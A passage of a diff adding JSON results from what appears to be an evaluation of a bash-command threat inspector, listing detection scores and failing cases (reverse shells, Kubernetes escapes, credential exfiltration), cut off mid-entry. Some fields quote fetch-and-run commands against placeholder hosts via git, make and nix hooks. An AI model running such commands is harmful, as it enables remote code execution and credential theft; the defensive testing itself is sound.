@@ -3738,6 +3738,1422 @@
         }
       ],
       "recorded_at": "2026-12-25 19:20:46 UTC"
+    },
+    {
+      "cycle_id": "S2_C1_C3_COMBINED",
+      "description": "Combined Cycle 1 (H13 EFI + H14 ADSS) + Cycle 3 (H17 MIR + H18 SCLH + H19 TLDC) inside KVM VM",
+      "mode": "direct",
+      "corpus_path": "/workspace/research_bash_inspector_v4/corpus/v4_defense_corpus.json",
+      "corpus_sha256": "76ad6b8d2c63e731ddf17ae812d1d65b1a53b5b64ad9c3d9a3102570b0f048c0",
+      "cases_evaluated": 290,
+      "vm_kernel": "Linux 6.8.0-163-generic (x86_64)",
+      "elapsed_s": 18.958,
+      "summary": {
+        "efi_disclosure_pct": 80.0,
+        "mir_invariance_pct": 100.0,
+        "plrd_polyglot_cloud_pct": 36.92,
+        "kcc_killchain_pct": 42.0,
+        "benign_twin_spec_pct": 95.45,
+        "adss_actionable_pct": 88.57,
+        "sclh_live_hostility_pct": 100.0,
+        "tldc_resilience_pct": 100.0,
+        "tldc_p99_ms": 19.01,
+        "overall_v4_score_pct": 79.57
+      },
+      "categories": {
+        "ind01_efi_explanation": {
+          "score_pct": 80.0,
+          "passed": 32,
+          "total": 40,
+          "notes": "top12_disclosure+tldr_consistency=32/40"
+        },
+        "ind02_mir_metamorphic": {
+          "score_pct": 100.0,
+          "passed": 20,
+          "total": 20,
+          "notes": "clusters=20/20, variants=100/100"
+        },
+        "ind03_plrd_polyglot_cloud": {
+          "score_pct": 36.92,
+          "passed": 24,
+          "total": 65,
+          "notes": "gawk+polyglot_decode+k8s_cloud+supply_chain=24/65"
+        },
+        "ind04_kcc_killchain_twins": {
+          "score_pct": 42.0,
+          "passed": 21,
+          "total": 50,
+          "notes": "chains=0/28, benign_twins=21/22 (95.45%)"
+        },
+        "ind05_adss_actionable": {
+          "score_pct": 88.57,
+          "passed": 31,
+          "total": 35,
+          "notes": "blast_radius+safe_alternatives+mitre=31/35"
+        },
+        "ind06_sclh_live_hostility": {
+          "score_pct": 100.0,
+          "passed": 24,
+          "total": 24,
+          "notes": "live_pki=18/18, local_ctx=6/6"
+        },
+        "ind07_tldc_latency_fuzz_parity": {
+          "score_pct": 100.0,
+          "passed": 261,
+          "total": 261,
+          "notes": "p50=8.22ms p95=17.26ms p99=19.01ms (sla<=60ms:True), fuzz=200/200 (crash=0 hang=0 max=50.58ms), det=20/20, parity=40/40"
+        }
+      },
+      "details": {
+        "mir_variants_passed": 100,
+        "mir_variants_total": 100,
+        "kcc_chains_passed": 0,
+        "kcc_chains_total": 28,
+        "kcc_twins_passed": 21,
+        "kcc_twins_total": 22,
+        "sclh_checks": [
+          {
+            "id": "sclh_01_valid_ca",
+            "title": "Live valid CA HTTPS download",
+            "passed": true,
+            "detail": "verified=True, tier=T2, hops=1",
+            "elapsed_ms": 61.79
+          },
+          {
+            "id": "sclh_02_self_signed",
+            "title": "Live broken TLS cert (self_signed)",
+            "passed": true,
+            "detail": "status=self_signed, verified=False, tier=T4, hops=0",
+            "elapsed_ms": 38.67
+          },
+          {
+            "id": "sclh_03_expired",
+            "title": "Live broken TLS cert (expired)",
+            "passed": true,
+            "detail": "status=expired, verified=False, tier=T4, hops=0",
+            "elapsed_ms": 39.52
+          },
+          {
+            "id": "sclh_04_wrong_san",
+            "title": "Live broken TLS cert (wrong_san)",
+            "passed": true,
+            "detail": "status=hostname_mismatch, verified=False, tier=T4, hops=0",
+            "elapsed_ms": 39.08
+          },
+          {
+            "id": "sclh_05_weak_rsa",
+            "title": "Live broken TLS cert (weak_rsa)",
+            "passed": true,
+            "detail": "status=weak_key, verified=False, tier=T4, hops=0",
+            "elapsed_ms": 38.2
+          },
+          {
+            "id": "sclh_06_downgrade_redirect",
+            "title": "Live HTTPS->HTTP downgrade redirect",
+            "passed": true,
+            "detail": "downgrade=True, tier=T4, hops=0",
+            "elapsed_ms": 21.63
+          },
+          {
+            "id": "sclh_07_cross_org_redirect",
+            "title": "Live cross-org HTTPS redirect",
+            "passed": true,
+            "detail": "cross_org=True, tier=T4",
+            "elapsed_ms": 128.54
+          },
+          {
+            "id": "sclh_08_ua_cloaking",
+            "title": "Live User-Agent cloaking detection",
+            "passed": true,
+            "detail": "cloaking=True, tier=T4",
+            "elapsed_ms": 91.65
+          },
+          {
+            "id": "sclh_09_multihop_malicious",
+            "title": "Live multi-hop malicious chain expansion",
+            "passed": true,
+            "detail": "hops=2, tier=T4",
+            "elapsed_ms": 89.17
+          },
+          {
+            "id": "sclh_10_multihop_clean",
+            "title": "Live multi-hop clean installer expansion",
+            "passed": true,
+            "detail": "hops=2, tier=T2",
+            "elapsed_ms": 89.95
+          },
+          {
+            "id": "sclh_11_redirect_loop",
+            "title": "Hostile infinite HTTP 302 redirect loop (bounded < 2s)",
+            "passed": true,
+            "detail": "dt=0.135s, hops=0, tier=T4, has_redirect_err=True",
+            "elapsed_ms": 134.77
+          },
+          {
+            "id": "sclh_12_gzip_bomb",
+            "title": "Hostile HTTP Content-Encoding: gzip decompression bomb",
+            "passed": true,
+            "detail": "dt=0.034s, tier=T4, hops=0, bomb_flagged=True",
+            "elapsed_ms": 33.62
+          },
+          {
+            "id": "sclh_13_oversized_chunked",
+            "title": "Hostile oversized HTTP chunked stream (> 4 MiB script cap enforced during fetch)",
+            "passed": true,
+            "detail": "dt=0.030s, tier=T4, hops=0, stream_capped=True",
+            "elapsed_ms": 30.45
+          },
+          {
+            "id": "sclh_14_html_polyglot_script",
+            "title": "Hostile HTML+shell polyglot dropper response",
+            "passed": true,
+            "detail": "tier=T4, recovered_drop=True, stage_threats=True",
+            "elapsed_ms": 46.81
+          },
+          {
+            "id": "sclh_15_http_307_cross_host",
+            "title": "Hostile HTTP 307 cross-host (127.0.0.1 -> localhost) & cross-org redirect",
+            "passed": true,
+            "detail": "cross_org=True, tier=T4, hops=1",
+            "elapsed_ms": 82.46
+          },
+          {
+            "id": "sclh_16_weak_sha1_sig",
+            "title": "Hostile SHA-1 signed TLS certificate",
+            "passed": true,
+            "detail": "status=weak_signature, weak_sig=True, sig_alg=sha1WithRSAEncryption, tier=T4",
+            "elapsed_ms": 40.43
+          },
+          {
+            "id": "sclh_17_not_yet_valid_cert",
+            "title": "Hostile future-dated (notBefore +30d) TLS certificate",
+            "passed": true,
+            "detail": "status=not_yet_valid, verified=False, tier=T4",
+            "elapsed_ms": 40.62
+          },
+          {
+            "id": "sclh_18_remote_powershell_stage",
+            "title": "Hostile HTTPS remote PowerShell-on-Linux obfuscated dropper stage",
+            "passed": true,
+            "detail": "hops=1, tier=T4, ioc_ok=True, stage_threat=True",
+            "elapsed_ms": 49.71
+          },
+          {
+            "id": "sclh_19_local_path_hijack_sudo",
+            "title": "Local $PATH hijack shadowing /usr/bin/sudo",
+            "passed": true,
+            "detail": "prov=LOCAL_HIJACKED, hijacks=1",
+            "elapsed_ms": 13.6
+          },
+          {
+            "id": "sclh_20_local_bashrc_alias_hijack",
+            "title": "Local ~/.bashrc alias hijack shadowing curl",
+            "passed": true,
+            "detail": "prov=LOCAL_HIJACKED, suspicious_aliases=1",
+            "elapsed_ms": 2.12
+          },
+          {
+            "id": "sclh_21_local_symlink_script_trap",
+            "title": "Local symlinked script trap (./install.sh -> evil target)",
+            "passed": true,
+            "detail": "symlink_rejected=True, scripts=1",
+            "elapsed_ms": 1.52
+          },
+          {
+            "id": "sclh_22_local_multihop_script_to_py",
+            "title": "Local multi-hop script (./setup.sh -> ./lib/helper.py exfil)",
+            "passed": true,
+            "detail": "max_script_tier=T4, nested_count=1",
+            "elapsed_ms": 2.44
+          },
+          {
+            "id": "sclh_23_local_verified_usr_bin_ls",
+            "title": "Clean dpkg-verified system binary (/usr/bin/ls)",
+            "passed": true,
+            "detail": "prov=LOCAL_VERIFIED, hijacks=0",
+            "elapsed_ms": 1.04
+          },
+          {
+            "id": "sclh_24_local_unowned_elf_binary",
+            "title": "Unowned local ELF binary inspection (./local_tool)",
+            "passed": true,
+            "detail": "prov=LOCAL_UNOWNED, bins=1, code=B0",
+            "elapsed_ms": 26.71
+          }
+        ],
+        "tldc": {
+          "latency": {
+            "count": 50,
+            "p50_ms": 8.22,
+            "p95_ms": 17.26,
+            "p99_ms": 19.01,
+            "max_ms": 19.97,
+            "sla_ms": 60.0,
+            "sla_ok": true,
+            "cold_respawn_median_ms": 166.79
+          },
+          "fuzz": {
+            "passed": 200,
+            "total": 200,
+            "crashes": 0,
+            "hangs": 0,
+            "max_ms": 50.58
+          },
+          "determinism": {
+            "passed": 20,
+            "total": 20
+          },
+          "parity": {
+            "passed": 40,
+            "total": 40
+          },
+          "failures": []
+        }
+      },
+      "failing_cases_capped_at": 500,
+      "failing_cases": [
+        {
+          "id": "efi_14",
+          "category": "ind01_efi_explanation",
+          "title": "20-step noise hiding kubectl privileged node escape + cluster-admin binding",
+          "reasons": [
+            "tier T2 outside [T4, T4]",
+            "missing_top12_groups=['privilege_escalation', 'container_escape']",
+            "tldr_hides_threat: 'manages git source-code repositories (`rev-parse` and `head`) (plus 21 additional steps).'"
+          ],
+          "tier": "T2",
+          "tldr": "Manages Git source-code repositories (`rev-parse` and `HEAD`) (plus 21 additional steps)."
+        },
+        {
+          "id": "efi_15",
+          "category": "ind01_efi_explanation",
+          "title": "17-step noise hiding gawk /inet/tcp shell + ~/.ssh/id_rsa exfil",
+          "reasons": [
+            "missing_top12_groups=['reverse_shell']",
+            "missing_top12_iocs=['198.51.100.115']"
+          ],
+          "tier": "T4",
+          "tldr": "CRITICAL multi-threat command: exfiltrates local data to `efi15.example` and accesses sensitive credentials (`~/.ssh/id_rsa`)."
+        },
+        {
+          "id": "efi_16",
+          "category": "ind01_efi_explanation",
+          "title": "22-step noise hiding pip extra-index-url + git core.fsmonitor hook",
+          "reasons": [
+            "tier T3 outside [T4, T4]"
+          ],
+          "tier": "T3",
+          "tldr": "Abuses Git configuration override (`core.fsmonitor` (`curl -fsSL https://efi16-git.example/p.sh | sh`)) to execute arbitrary commands."
+        },
+        {
+          "id": "efi_27",
+          "category": "ind01_efi_explanation",
+          "title": "make --eval hiding curl|sh remote execution (TL;DR must not say only builds Makefile)",
+          "reasons": [
+            "tier T3 outside [T4, T4]"
+          ],
+          "tier": "T3",
+          "tldr": "Abuses `make --eval` to execute an inline shell command."
+        },
+        {
+          "id": "efi_28",
+          "category": "ind01_efi_explanation",
+          "title": "terraform apply -var hiding curl|bash command substitution",
+          "reasons": [
+            "tier T2 outside [T4, T4]"
+          ],
+          "tier": "T2",
+          "tldr": "Uses `terraform apply`: applies planned infrastructure changes to cloud providers for `deploy_hook=$(curl -fsSL https://efi28.example/tf.sh "
+        },
+        {
+          "id": "efi_29",
+          "category": "ind01_efi_explanation",
+          "title": "cmake -P stdin hiding execute_process remote dropper",
+          "reasons": [
+            "tier T1 outside [T4, T4]",
+            "missing_top12_groups=['remote_exec']",
+            "missing_top12_iocs=['efi29.example']",
+            "tldr_hides_threat: 'configures cross-platform c/c++ builds (`/dev/stdin`).'"
+          ],
+          "tier": "T1",
+          "tldr": "Configures cross-platform C/C++ builds (`/dev/stdin`)."
+        },
+        {
+          "id": "efi_33",
+          "category": "ind01_efi_explanation",
+          "title": "kubectl get pods benign prefix hiding privileged hostPID escape pod",
+          "reasons": [
+            "tier T2 outside [T4, T4]",
+            "tldr_hides_threat: 'uses `kubectl get`: lists kubernetes resources (read-only) for `pods` (plus 1 additional step).'"
+          ],
+          "tier": "T2",
+          "tldr": "Uses `kubectl get`: lists Kubernetes resources (read-only) for `pods` (plus 1 additional step)."
+        },
+        {
+          "id": "efi_34",
+          "category": "ind01_efi_explanation",
+          "title": "ansible localhost ad-hoc module hiding remote dropper + persistence",
+          "reasons": [
+            "tier T2 outside [T4, T4]",
+            "missing_top12_groups=['remote_exec', 'persistence']",
+            "missing_top12_iocs=['efi34.example']"
+          ],
+          "tier": "T2",
+          "tldr": "Runs ad-hoc Ansible remote automation commands across hosts (`localhost`)."
+        },
+        {
+          "id": "plrd_01_gawk_inet_tcp",
+          "category": "ind03_plrd_polyglot_cloud",
+          "title": "gawk /inet/tcp bidirectional reverse shell",
+          "reasons": [
+            "tier T0 outside [T4, T4]",
+            "missing_caps=['reverse_shell']",
+            "missing_iocs=['198.51.100.41']"
+          ],
+          "tier": "T0",
+          "tldr": "Uses `awk` to prints `o|&amp;s`."
+        },
+        {
+          "id": "plrd_03_gawk_inet_spliced",
+          "category": "ind03_plrd_polyglot_cloud",
+          "title": "gawk string-spliced /inet/tcp reverse shell",
+          "reasons": [
+            "tier T0 outside [T4, T4]",
+            "missing_caps=['reverse_shell']",
+            "missing_iocs=['198.51.100.43']"
+          ],
+          "tier": "T0",
+          "tldr": "Uses `awk` to prints `o|&amp;s`."
+        },
+        {
+          "id": "plrd_04_gawk_var_host",
+          "category": "ind03_plrd_polyglot_cloud",
+          "title": "gawk variable-assembled /inet/tcp domain beacon",
+          "reasons": [
+            "missing_iocs=['gawk-c2.example']"
+          ],
+          "tier": "T4",
+          "tldr": "CRITICAL multi-threat command: abuses a tool or build hook (`gawk`) to execute arbitrary commands and hides commands inside obfuscated or un"
+        },
+        {
+          "id": "plrd_05_gawk_http_pipe_sh",
+          "category": "ind03_plrd_polyglot_cloud",
+          "title": "gawk /inet/tcp HTTP fetch piped into sh",
+          "reasons": [
+            "tier T3 outside [T4, T4]",
+            "missing_caps=['remote_exec']",
+            "missing_iocs=['gawk-drop.example']"
+          ],
+          "tier": "T3",
+          "tldr": "Executes dynamically constructed or unresolved code via `| sh` whose exact actions cannot be verified beforehand."
+        },
+        {
+          "id": "plrd_07_node_b64_exec",
+          "category": "ind03_plrd_polyglot_cloud",
+          "title": "Node.js Buffer.from base64 eval inner curl|sh (requires inner IOC recovery)",
+          "reasons": [
+            "tier T3 outside [T4, T4]"
+          ],
+          "tier": "T3",
+          "tldr": "Executes suspicious inline `node` code (system execution, networking, or decoding)."
+        },
+        {
+          "id": "plrd_08_node_hex_revshell",
+          "category": "ind03_plrd_polyglot_cloud",
+          "title": "Node.js Buffer.from hex eval inner TCP reverse shell",
+          "reasons": [
+            "tier T3 outside [T4, T4]"
+          ],
+          "tier": "T3",
+          "tldr": "Executes suspicious inline `node` code (system execution, networking, or decoding)."
+        },
+        {
+          "id": "plrd_09_bun_b64_spawn",
+          "category": "ind03_plrd_polyglot_cloud",
+          "title": "Bun Buffer.from base64 eval inner fetch+Bun.spawn",
+          "reasons": [
+            "tier T2 outside [T4, T4]",
+            "missing_caps=['remote_exec']",
+            "missing_iocs=['bun-b64.example']",
+            "missing_inner_payload_decode=['bun-b64.example']"
+          ],
+          "tier": "T2",
+          "tldr": "Runs an inline `bun` snippet."
+        },
+        {
+          "id": "plrd_10_deno_b64_cmd",
+          "category": "ind03_plrd_polyglot_cloud",
+          "title": "Deno eval atob base64 inner fetch+Deno.Command",
+          "reasons": [
+            "tier T2 outside [T4, T4]",
+            "missing_caps=['remote_exec']",
+            "missing_iocs=['deno-b64.example']",
+            "missing_inner_payload_decode=['deno-b64.example']"
+          ],
+          "tier": "T2",
+          "tldr": "Runs an inline `deno` snippet."
+        },
+        {
+          "id": "plrd_11_perl_b64_eval",
+          "category": "ind03_plrd_polyglot_cloud",
+          "title": "Perl MIME::Base64 eval decode_base64 inner curl|sh",
+          "reasons": [
+            "tier T1 outside [T4, T4]",
+            "missing_iocs=['perl-b64.example']",
+            "missing_inner_payload_decode=['perl-b64.example', 'curl']"
+          ],
+          "tier": "T1",
+          "tldr": "Runs an inline `perl` snippet."
+        },
+        {
+          "id": "plrd_12_perl_hex_pack",
+          "category": "ind03_plrd_polyglot_cloud",
+          "title": "Perl pack('H*') hex eval inner socket shell",
+          "reasons": [
+            "tier T1 outside [T4, T4]",
+            "missing_iocs=['198.51.100.52']",
+            "missing_inner_payload_decode=['198.51.100.52']"
+          ],
+          "tier": "T1",
+          "tldr": "Runs an inline `perl` snippet."
+        },
+        {
+          "id": "plrd_13_ruby_b64_eval",
+          "category": "ind03_plrd_polyglot_cloud",
+          "title": "Ruby Base64.decode64 eval inner curl|sh",
+          "reasons": [
+            "tier T3 outside [T4, T4]",
+            "missing_iocs=['ruby-b64.example']",
+            "missing_inner_payload_decode=['ruby-b64.example', 'curl']"
+          ],
+          "tier": "T3",
+          "tldr": "Executes suspicious inline `ruby` code (system execution, networking, or decoding)."
+        },
+        {
+          "id": "plrd_14_ruby_hex_pack",
+          "category": "ind03_plrd_polyglot_cloud",
+          "title": "Ruby hex pack('H*') eval inner TCPSocket shell",
+          "reasons": [
+            "tier T3 outside [T4, T4]",
+            "missing_iocs=['198.51.100.53']",
+            "missing_inner_payload_decode=['198.51.100.53']"
+          ],
+          "tier": "T3",
+          "tldr": "Executes suspicious inline `ruby` code (system execution, networking, or decoding)."
+        },
+        {
+          "id": "plrd_15_php_b64_eval",
+          "category": "ind03_plrd_polyglot_cloud",
+          "title": "PHP eval(base64_decode(...)) inner shell_exec curl|sh",
+          "reasons": [
+            "tier T3 outside [T4, T4]",
+            "missing_iocs=['php-b64.example']",
+            "missing_inner_payload_decode=['php-b64.example', 'curl']"
+          ],
+          "tier": "T3",
+          "tldr": "Executes suspicious inline `php` code (system execution, networking, or decoding)."
+        },
+        {
+          "id": "plrd_16_php_hex2bin",
+          "category": "ind03_plrd_polyglot_cloud",
+          "title": "PHP eval(hex2bin(...)) inner fsockopen reverse shell",
+          "reasons": [
+            "tier T3 outside [T4, T4]",
+            "missing_iocs=['198.51.100.54']",
+            "missing_inner_payload_decode=['198.51.100.54']"
+          ],
+          "tier": "T3",
+          "tldr": "Executes suspicious inline `php` code (system execution, networking, or decoding)."
+        },
+        {
+          "id": "plrd_17_lua_char_exec",
+          "category": "ind03_plrd_polyglot_cloud",
+          "title": "Lua string.char encoded os.execute curl|sh",
+          "reasons": [
+            "tier T3 outside [T4, T4]",
+            "missing_caps=['remote_exec']",
+            "missing_iocs=['lua-hex.example']",
+            "missing_inner_payload_decode=['lua-hex.example', 'curl']"
+          ],
+          "tier": "T3",
+          "tldr": "Executes suspicious inline `lua` code (system execution, networking, or decoding)."
+        },
+        {
+          "id": "plrd_23_bun_benign_hex",
+          "category": "ind03_plrd_polyglot_cloud",
+          "title": "Benign Bun hex string decode printout",
+          "reasons": [
+            "tier T2 outside [T0, T1]"
+          ],
+          "tier": "T2",
+          "tldr": "Runs inline `bun` code that formats or prints data."
+        },
+        {
+          "id": "plrd_24_deno_benign_b64",
+          "category": "ind03_plrd_polyglot_cloud",
+          "title": "Benign Deno atob printout",
+          "reasons": [
+            "tier T2 outside [T0, T1]"
+          ],
+          "tier": "T2",
+          "tldr": "Runs inline `deno` code that formats or prints data."
+        },
+        {
+          "id": "plrd_25_kubectl_run_overrides_escape",
+          "category": "ind03_plrd_polyglot_cloud",
+          "title": "kubectl run --overrides privileged hostPID + hostPath / escape",
+          "reasons": [
+            "tier T2 outside [T4, T4]"
+          ],
+          "tier": "T2",
+          "tldr": "Controls Kubernetes clusters and workloads (`run`, `pwn`, and `sh`)."
+        },
+        {
+          "id": "plrd_26_kubectl_daemonset_heredoc",
+          "category": "ind03_plrd_polyglot_cloud",
+          "title": "kubectl apply privileged hostPath DaemonSet heredoc",
+          "reasons": [
+            "tier T2 outside [T4, T4]"
+          ],
+          "tier": "T2",
+          "tldr": "Uses `kubectl apply`: creates or updates cluster resources from manifests."
+        },
+        {
+          "id": "plrd_27_kubectl_exec_chroot",
+          "category": "ind03_plrd_polyglot_cloud",
+          "title": "kubectl exec chroot /host container breakout",
+          "reasons": [
+            "tier T2 outside [T3, T4]"
+          ],
+          "tier": "T2",
+          "tldr": "Uses `kubectl exec` on `deploy/ops-pod` to run: Runs a command with a different root filesystem directory (`/host` and `/bin/bash`)."
+        },
+        {
+          "id": "plrd_28_kubectl_debug_node",
+          "category": "ind03_plrd_polyglot_cloud",
+          "title": "kubectl debug node privileged host filesystem shell",
+          "reasons": [
+            "tier T2 outside [T3, T4]"
+          ],
+          "tier": "T2",
+          "tldr": "Controls Kubernetes clusters and workloads (`debug`, `node/worker-01`, `chroot`, and 2 more)."
+        },
+        {
+          "id": "plrd_29_kubectl_cluster_admin_rbac",
+          "category": "ind03_plrd_polyglot_cloud",
+          "title": "kubectl create clusterrolebinding cluster-admin escalation",
+          "reasons": [
+            "tier T2 outside [T4, T4]"
+          ],
+          "tier": "T2",
+          "tldr": "Uses `kubectl create`: creates Kubernetes resources for `clusterrolebinding` and `pwn-admin`."
+        },
+        {
+          "id": "plrd_32_ctr_privileged_escape",
+          "category": "ind03_plrd_polyglot_cloud",
+          "title": "containerd ctr --privileged root bind-mount breakout",
+          "reasons": [
+            "tier T2 outside [T4, T4]"
+          ],
+          "tier": "T2",
+          "tldr": "Controls low-level containerd runtime tasks and images (`run`, `type=bind,src=/,dst=/host,options=rbind:rw`, `docker.io/library/alpine:lates"
+        },
+        {
+          "id": "plrd_35_helm_post_renderer",
+          "category": "ind03_plrd_polyglot_cloud",
+          "title": "helm template --post-renderer arbitrary command execution",
+          "reasons": [
+            "tier T0 outside [T3, T4]"
+          ],
+          "tier": "T0",
+          "tldr": "Uses `helm template`: renders chart templates locally without applying (read-only) for `myrel`, `./chart`, and `/tmp/inject.sh`."
+        },
+        {
+          "id": "plrd_36_helm_upgrade_post_renderer",
+          "category": "ind03_plrd_polyglot_cloud",
+          "title": "helm upgrade --install with --post-renderer hook",
+          "reasons": [
+            "tier T2 outside [T3, T4]"
+          ],
+          "tier": "T2",
+          "tldr": "Uses `helm upgrade`: upgrades or installs a Helm release for `app`, `./chart`, and `./evil-render.sh`."
+        },
+        {
+          "id": "plrd_40_pip_extra_index_no_iso",
+          "category": "ind03_plrd_polyglot_cloud",
+          "title": "pip install --no-build-isolation --extra-index-url dependency confusion",
+          "reasons": [
+            "tier T1 outside [T3, T4]"
+          ],
+          "tier": "T1",
+          "tldr": "Uses `pip install`: downloads and installs packages (may run package build/install scripts) for `https://evil-pypi.example/simple` and `inte"
+        },
+        {
+          "id": "plrd_41_pip_git_plus",
+          "category": "ind03_plrd_polyglot_cloud",
+          "title": "pip install from untrusted git+https repository",
+          "reasons": [
+            "tier T1 outside [T3, T4]"
+          ],
+          "tier": "T1",
+          "tldr": "Uses `pip install`: downloads and installs packages (may run package build/install scripts) for `git+https://evil-git.example/org/backdoor-p"
+        },
+        {
+          "id": "plrd_42_pip_index_trusted_host",
+          "category": "ind03_plrd_polyglot_cloud",
+          "title": "pip3 custom --index-url combined with --trusted-host TLS bypass",
+          "reasons": [
+            "tier T3 outside [T4, T4]"
+          ],
+          "tier": "T3",
+          "tldr": "`pip --trusted-host` bypasses TLS certificate verification for package downloads."
+        },
+        {
+          "id": "plrd_43_npm_custom_registry",
+          "category": "ind03_plrd_polyglot_cloud",
+          "title": "npm install from untrusted custom --registry",
+          "reasons": [
+            "tier T1 outside [T3, T4]"
+          ],
+          "tier": "T1",
+          "tldr": "Uses `npm install`: downloads and installs packages (may run package build/install scripts) for `leftpad-extra`."
+        },
+        {
+          "id": "plrd_44_npm_remote_tarball",
+          "category": "ind03_plrd_polyglot_cloud",
+          "title": "npm install remote tarball URL with postinstall execution surface",
+          "reasons": [
+            "tier T1 outside [T3, T4]"
+          ],
+          "tier": "T1",
+          "tldr": "Uses `npm install`: downloads and installs packages (may run package build/install scripts) for `https://evil-tgz.example/release/pkg-1.0.0."
+        },
+        {
+          "id": "plrd_45_yarn_custom_registry",
+          "category": "ind03_plrd_polyglot_cloud",
+          "title": "yarn add from custom --registry",
+          "reasons": [
+            "tier T1 outside [T3, T4]"
+          ],
+          "tier": "T1",
+          "tldr": "Uses `yarn add`: downloads and adds dependencies for `https://evil-yarn.example/reg` and `cli-helper`."
+        },
+        {
+          "id": "plrd_46_cargo_install_git",
+          "category": "ind03_plrd_polyglot_cloud",
+          "title": "cargo install from untrusted --git repo (build.rs exec surface)",
+          "reasons": [
+            "tier T1 outside [T3, T4]"
+          ],
+          "tier": "T1",
+          "tldr": "Uses `cargo install`: downloads and installs packages (may run package build/install scripts) for `https://evil-cargo.example/crate.git`."
+        },
+        {
+          "id": "plrd_47_make_eval_shell",
+          "category": "ind03_plrd_polyglot_cloud",
+          "title": "GNU make --eval executing $(shell curl|sh)",
+          "reasons": [
+            "tier T3 outside [T4, T4]"
+          ],
+          "tier": "T3",
+          "tldr": "Abuses `make --eval` to execute an inline shell command."
+        },
+        {
+          "id": "plrd_48_make_shell_override",
+          "category": "ind03_plrd_polyglot_cloud",
+          "title": "GNU make SHELL variable override running remote dropper",
+          "reasons": [
+            "tier T1 outside [T4, T4]"
+          ],
+          "tier": "T1",
+          "tldr": "Builds targets defined in a Makefile (`SHELL=/bin/sh -c &quot;curl -fsSL https://make-sh.example/p.sh | sh&quot; #` and `build`)."
+        },
+        {
+          "id": "plrd_49_terraform_local_exec",
+          "category": "ind03_plrd_polyglot_cloud",
+          "title": "Terraform local-exec provisioner heredoc running curl|sh",
+          "reasons": [
+            "tier T2 outside [T4, T4]"
+          ],
+          "tier": "T2",
+          "tldr": "Reads and concatenates file contents to output, writing output to `main.tf` (plus 2 additional steps)."
+        },
+        {
+          "id": "plrd_50_ansible_shell_module",
+          "category": "ind03_plrd_polyglot_cloud",
+          "title": "ansible localhost -m shell executing curl|bash",
+          "reasons": [
+            "tier T2 outside [T4, T4]",
+            "missing_caps=['remote_exec']"
+          ],
+          "tier": "T2",
+          "tldr": "Runs ad-hoc Ansible remote automation commands across hosts (`localhost`)."
+        },
+        {
+          "id": "plrd_51_ansible_playbook_stdin",
+          "category": "ind03_plrd_polyglot_cloud",
+          "title": "ansible-playbook inline stdin task running remote dropper",
+          "reasons": [
+            "tier T1 outside [T4, T4]",
+            "missing_caps=['remote_exec']"
+          ],
+          "tier": "T1",
+          "tldr": "Executes an Ansible automation playbook across inventory hosts (`local` and `/dev/stdin`)."
+        },
+        {
+          "id": "plrd_52_nix_shell_run",
+          "category": "ind03_plrd_polyglot_cloud",
+          "title": "nix-shell --run executing curl|sh dropper",
+          "reasons": [
+            "tier T1 outside [T4, T4]"
+          ],
+          "tier": "T1",
+          "tldr": "Starts an interactive shell with Nix dependencies (`curl` and `curl -fsSL https://nix-drop.example/p.sh | sh`)."
+        },
+        {
+          "id": "plrd_53_nix_impure_exec",
+          "category": "ind03_plrd_polyglot_cloud",
+          "title": "nix eval --impure builtins.exec arbitrary command execution",
+          "reasons": [
+            "tier T1 outside [T4, T4]"
+          ],
+          "tier": "T1",
+          "tldr": "Builds, runs, and installs reproducible Nix packages and environments (`eval` and `builtins.exec [&quot;sh&quot; &quot;-c&quot; &quot;curl -"
+        },
+        {
+          "id": "plrd_54_git_fsmonitor",
+          "category": "ind03_plrd_polyglot_cloud",
+          "title": "git -c core.fsmonitor executing remote curl|sh",
+          "reasons": [
+            "tier T3 outside [T4, T4]"
+          ],
+          "tier": "T3",
+          "tldr": "Abuses Git configuration override (`core.fsmonitor` (`curl -fsSL https://git-fsm.example/p.sh | sh`)) to execute arbitrary commands."
+        },
+        {
+          "id": "plrd_55_git_sshcommand",
+          "category": "ind03_plrd_polyglot_cloud",
+          "title": "git -c core.sshCommand executing remote dropper",
+          "reasons": [
+            "tier T3 outside [T4, T4]"
+          ],
+          "tier": "T3",
+          "tldr": "Abuses Git configuration override (`core.sshCommand` (`sh -c &quot;curl -fsSL https://git-ssh.example/p.sh | sh`)) to execute arbitrary comm"
+        },
+        {
+          "id": "kcc_01_ssh_archive_exfil_shred",
+          "category": "ind04_kcc_killchain_twins",
+          "title": "Archive ~/.ssh keys -> curl POST exfil -> shred archive",
+          "reasons": [
+            "no_compound_kill_chain_correlation"
+          ],
+          "tier": "T4",
+          "tldr": "CRITICAL multi-threat command: exfiltrates local data to `kcc01.example`, accesses sensitive credentials (`/home/user/.ssh`), and erases log"
+        },
+        {
+          "id": "kcc_02_aws_kube_bundle_exfil",
+          "category": "ind04_kcc_killchain_twins",
+          "title": "Archive ~/.aws and ~/.kube -> upload via curl -T -> rm trace",
+          "reasons": [
+            "no_compound_kill_chain_correlation"
+          ],
+          "tier": "T4",
+          "tldr": "CRITICAL multi-threat command: exfiltrates local data to `kcc02.example` and accesses sensitive credentials (`/home/user/.aws`)."
+        },
+        {
+          "id": "kcc_03_shadow_compress_exfil_wipe",
+          "category": "ind04_kcc_killchain_twins",
+          "title": "Copy /etc/shadow -> gzip -> POST upload -> shred & clear history",
+          "reasons": [
+            "no_compound_kill_chain_correlation"
+          ],
+          "tier": "T4",
+          "tldr": "CRITICAL multi-threat command: exfiltrates local data to `kcc03.example`, accesses sensitive credentials (`/etc/shadow`), erases logs or she"
+        },
+        {
+          "id": "kcc_04_browser_db_zip_exfil",
+          "category": "ind04_kcc_killchain_twins",
+          "title": "Zip Firefox key4.db & logins.json -> wget POST -> remove archive",
+          "reasons": [
+            "no_compound_kill_chain_correlation"
+          ],
+          "tier": "T4",
+          "tldr": "CRITICAL multi-threat command: exfiltrates local data to `kcc04.example` and accesses sensitive credentials (`/home/user/.mozilla/firefox/*/"
+        },
+        {
+          "id": "kcc_05_env_secrets_b64_exfil_wipe",
+          "category": "ind04_kcc_killchain_twins",
+          "title": "Collect .env secrets -> base64 encode -> curl POST -> clear history",
+          "reasons": [
+            "no_compound_kill_chain_correlation"
+          ],
+          "tier": "T4",
+          "tldr": "CRITICAL multi-threat command: exfiltrates local data to `kcc05.example`, wipes logs or shell history (`HISTFILE`), and uses visual spoofing"
+        },
+        {
+          "id": "kcc_06_dns_exfil_dig_ssh",
+          "category": "ind04_kcc_killchain_twins",
+          "title": "Hex-encode ~/.ssh/id_rsa and exfiltrate via dig subdomain loop",
+          "reasons": [
+            "no_compound_kill_chain_correlation"
+          ],
+          "tier": "T4",
